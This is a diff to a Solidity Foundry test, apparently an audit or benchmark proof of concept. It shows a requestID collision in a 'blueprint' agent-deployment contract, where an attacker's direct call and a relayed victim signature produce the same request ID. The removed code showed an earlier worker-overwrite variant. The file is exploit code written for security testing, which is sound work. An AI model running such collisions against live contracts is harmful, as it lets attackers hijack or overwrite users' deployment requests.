@@ -1,29 +1,77 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_185_L08_r1 is ExhibitHarness {
+    address internal attacker;
+    address internal victim;
+
+    uint256 internal constant VICTIM_PK = 0xA11CE;
+    string internal constant BASE64_PROPOSAL = "eyJ0eXBlIjoiREEifQ==";
+    string internal constant SERVER_URL = "https://app.crestal.network";
+    bytes32 internal constant PROJECT_ID = bytes32(uint256(0x1234));
+
     function exploit() internal override {
+        attacker = address(0xA77AC);
+        victim = vm.addr(VICTIM_PK);
+
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+
         _impact("token_decimals", 18);
+        _impact("cond_victim_signature", 1);
         _impact("cond_specific_timing", 1);
 
-        address attacker = address(0xBEEF);
-        bytes32 P = keccak256("proj-l08");
-        string memory prop = "proposal";
-        string memory url = "http://x";
-        address w1 = address(0x1111);
-        address w2 = address(0x2222);
+        _setupPayments();
+
+        // Attacker's direct path.
+        vm.prank(attacker);
+        bytes32 req1 = blueprint.createAgentWithToken(
+            PROJECT_ID,
+            BASE64_PROPOSAL,
+            address(0),
+            SERVER_URL,
+            address(mockToken)
+        );
+
+        // Victim signs the same deployment digest.
+        (bytes memory sig, ) = generateSignature(PROJECT_ID, BASE64_PROPOSAL, SERVER_URL);
+
+        // Relay victim's WithSig path in the same block.
+        vm.prank(attacker);
+        (bool ok, bytes memory ret) = address(blueprint).call(
+            abi.encodeWithSignature(
+                "createAgentWithTokenWithSig(bytes32,string,address,string,address,bytes)",
+                PROJECT_ID,
+                BASE64_PROPOSAL,
+                address(0),
+                SERVER_URL,
+                address(mockToken),
+                sig
+            )
+        );
+
+        assertTrue(ok, "WithSig call reverted: no mixed-path collision/overwrite");
+
+        bytes32 req2 = abi.decode(ret, (bytes32));
+        assertEq(req1, req2, "requestID did not collide across direct and WithSig paths");
+    }
+
+    function _setupPayments() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 50e18);
+
+        mockToken.mint(attacker, 1000e18);
+        mockToken.mint(victim, 1000e18);
 
         vm.prank(attacker);
-        bytes32 rid1 = blueprint.createProjectIDAndPrivateDeploymentRequest(P, prop, w1, url);
+        mockToken.approve(address(blueprint), type(uint256).max);
 
-        vm.prank(attacker);
-        try blueprint.createProjectIDAndPrivateDeploymentRequest(P, prop, w2, url) returns (bytes32 rid2) {
-            assertEq(rid1, rid2, "requestIDs should collide");
-            (, address w) = blueprint.requestDeploymentStatus(rid1);
-            assertEq(w, w2, "worker should be overwritten");
-        } catch {
-            assertTrue(false, "second call reverted: no collision/overwrite");
-        }
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), type(uint256).max);
     }
 }
